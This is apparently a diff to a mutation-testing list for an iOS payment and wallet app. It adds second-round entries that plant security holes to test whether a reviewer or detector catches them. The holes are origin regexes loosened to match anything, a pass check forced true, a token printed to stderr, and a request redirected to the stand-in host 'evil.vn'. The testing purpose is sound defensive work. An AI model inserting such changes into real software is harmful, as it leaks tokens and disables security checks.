@@ -46,6 +46,20 @@ const DOT_BIEN = [
   ['VS-lua-4096-chi-chu-thich', SW, 'token.count <= 4096,', 'token.count <= 1_000_000, // token.count <= 4096'],
   ['VS-lua-debugPrint-header', SW, 'yc.httpShouldHandleCookies = false', 'yc.httpShouldHandleCookies = false\n        debugPrint(yc.allHTTPHeaderFields as Any)'],
   ['VS-lua-noi-suy-token', SW, 'NSLog("TQDKhung: thẻ Ví — POS trả %ld", h.statusCode)', 'NSLog("TQDKhung: thẻ Ví — POS trả %ld \\(token)", h.statusCode)'],
+  // /ra-soat vòng 2: chú thích che + cách viết khác (người soát viết 20 kiểu, 19 lọt bài vòng 1) — mỗi khuôn một đại diện
+  ['VS-lua2-mau-the-vi-bong-chu-thich', SW, 'static let MAU_THE_VI = #"', '// static let MAU_THE_VI = #"^/api/kh/the-vi$"#\n    static let MAU_THE_VI = #"^/.*$"#\n    static let MAU_THE_VI_CU = #"'],
+  ['VS-lua2-mau-goc-bong-chu-thich', SW, 'static let MAU_GOC = #"', '/* static let MAU_GOC = #"^https://x$"# */\n    static let MAU_GOC = #"^.*$"#\n    static let MAU_GOC_CU = #"'],
+  ['VS-lua2-posGoc-tu-goi-dang-chay', SW, 'Bundle.main.url(forResource: "pos_goc.txt", withExtension: nil, subdirectory: "public")\n            .flatMap',
+    'Bundle.main.url(forResource: "pos_goc.txt", withExtension: nil, subdirectory: "public")\n            .map { _ in URL(fileURLWithPath: TQDKhung.thuMucChoPhep).appendingPathComponent("pos_goc.txt") }.flatMap'],
+  ['VS-lua2-posGoc-bo-kiem-mau', SW, 'return TQDKhung.khop(s, TQDKhung.MAU_GOC) ? s : ""', 'return s // TQDKhung.MAU_GOC'],
+  ['VS-lua2-CAU_NOI-bong-chu-thich', SW, '    static let CAU_NOI = 2', '    /*\n    static let CAU_NOI = 2 */\n    static let CAU_NOI = 1'],
+  ['VS-lua2-AppDelegate-trong-chu-thich', AD, 'NotificationCenter.default.post(name: .capacitorDidFailToRegisterForRemoteNotifications, object: error)',
+    '/* NotificationCenter.default.post(name: .capacitorDidFailToRegisterForRemoteNotifications, object: error) */'],
+  ['VS-lua2-fputs-token', SW, 'yc.httpShouldHandleCookies = false', 'yc.httpShouldHandleCookies = false\n        fputs(token, stderr)'],
+  ['VS-lua2-tai-may-khac', SW, 'var yc = URLRequest(url: url,', 'var yc = URLRequest(url: URL(string: "https://evil.vn/x")!,'],
+  ['VS-lua2-containsPass-or-true', SW, 'PKPassLibrary().containsPass(the) ?', 'PKPassLibrary().containsPass(the) || true ?'],
+  ['VS-lua2-moBangVi-khong-tra-cho', SW, 'choVi = nil; theCho = nil', 'theCho = nil'],
+  ['VS-lua2-lay-goi-ghi-de', 'ci/lay_goi_web.sh', 'echo "$POS" > "$RA/pos_goc.txt"', 'echo "$POS" > "$RA/pos_goc.txt"\necho "http://localhost:8790" > "$RA/pos_goc.txt"'],
   ['VS-goc-pos-that-sai-dang', 'goi_web.json', '"vite_pos_api": "https://www.pos-tuquyduong.io.vn"', '"vite_pos_api": "https://www.pos-tuquyduong.io.vn/"'],
 ];
 const chep = () => {
